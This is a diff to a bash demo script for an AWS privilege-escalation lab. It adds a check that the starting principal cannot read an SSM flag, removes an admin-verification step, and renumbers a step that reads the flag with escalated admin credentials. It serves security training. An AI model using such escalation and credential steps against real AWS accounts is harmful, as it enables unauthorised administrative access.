@@ -147,15 +147,22 @@ ACCOUNT_ID=$(aws sts get-caller-identity --query 'Account' --output text)
 echo "Account ID: $ACCOUNT_ID"
 echo -e "${GREEN}✓ Retrieved account ID${NC}\n"
 
-# [EXPLOIT] Step 4: Verify we don't have admin permissions yet
-echo -e "${YELLOW}Step 4: Verifying we don't have admin permissions yet${NC}"
+# [EXPLOIT] Step 4: Confirm starting principal cannot read the SSM flag
+# Negative test: the starting principal has no ssm:GetParameter. This replaces
+# the old iam list-users check, which no longer fails once the
+# situational-awareness recon baseline (iam:ListUsers) is attached.
+echo -e "${YELLOW}Step 4: Confirming starting principal cannot read SSM flag (expect AccessDenied)${NC}"
+FLAG_PARAM_NAME="/pathfinding-labs/flags/lambda-004-to-iam-002-to-admin"
 use_starting_creds
-echo "Attempting to list IAM users (should fail)..."
-show_cmd "Attacker" "aws iam list-users --max-items 1"
-if aws iam list-users --max-items 1 &> /dev/null; then
-    echo -e "${RED}Warning: Unexpectedly have admin permissions already${NC}"
+show_cmd "Attacker" "aws ssm get-parameter --name $FLAG_PARAM_NAME --region $AWS_REGION"
+PROVE_CANT_OUTPUT=$(aws ssm get-parameter --name "$FLAG_PARAM_NAME" --region "$AWS_REGION" 2>&1 || true)
+echo "$PROVE_CANT_OUTPUT"
+if echo "$PROVE_CANT_OUTPUT" | grep -q "AccessDenied\|is not authorized"; then
+    echo -e "${GREEN}✓ Confirmed: Cannot read the CTF flag without escalating (as expected)${NC}"
 else
-    echo -e "${GREEN}✓ Confirmed: Cannot list IAM users (as expected)${NC}"
+    echo -e "${RED}ERROR: Starting principal read the SSM flag without escalating.${NC}"
+    echo -e "${RED}Remove ssm:GetParameter from the starting principal's Terraform IAM policy.${NC}"
+    exit 1
 fi
 echo ""
 
@@ -484,29 +491,15 @@ if [[ ! $ADMIN_IDENTITY == *"$ADMIN_USER"* ]]; then
 fi
 echo -e "${GREEN}✓ Now using admin credentials${NC}\n"
 
-# [OBSERVATION] Step 19: Verify administrator access
-echo -e "${YELLOW}Step 19: Verifying administrator access${NC}"
-echo "Attempting to list IAM users with admin credentials..."
-echo ""
-
-show_cmd "ReadOnly" "aws iam list-users --max-items 3 --output table"
-if aws iam list-users --max-items 3 --output table; then
-    echo ""
-    echo -e "${GREEN}✓ Successfully listed IAM users!${NC}"
-    echo -e "${GREEN}✓ ADMIN ACCESS CONFIRMED${NC}"
-else
-    echo -e "${RED}✗ Failed to list users${NC}"
-    echo -e "${YELLOW}Note: IAM propagation can take longer than expected. Try waiting 30 more seconds and test again.${NC}"
-fi
 echo ""
 
 # Clean up temporary files (keep backup for cleanup script)
 rm -f /tmp/lambda_function.py /tmp/lambda_function.zip /tmp/response.json
 
-# [EXPLOIT] Step 20: Capture the CTF flag
+# [EXPLOIT] Step 19: Capture the CTF flag
 # The admin user has AdministratorAccess, which grants ssm:GetParameter implicitly.
 # Use those credentials to read the scenario flag from SSM Parameter Store.
-echo -e "${YELLOW}Step 20: Capturing CTF flag from SSM Parameter Store${NC}"
+echo -e "${YELLOW}Step 19: Capturing CTF flag from SSM Parameter Store${NC}"
 FLAG_PARAM_NAME="/pathfinding-labs/flags/lambda-004-to-iam-002-to-admin"
 show_attack_cmd "Attacker (now admin)" "aws ssm get-parameter --name \"$FLAG_PARAM_NAME\" --query 'Parameter.Value' --output text"
 FLAG_VALUE=$(aws ssm get-parameter --region "$AWS_REGION" --name "$FLAG_PARAM_NAME" --query 'Parameter.Value' --output text 2>/dev/null)
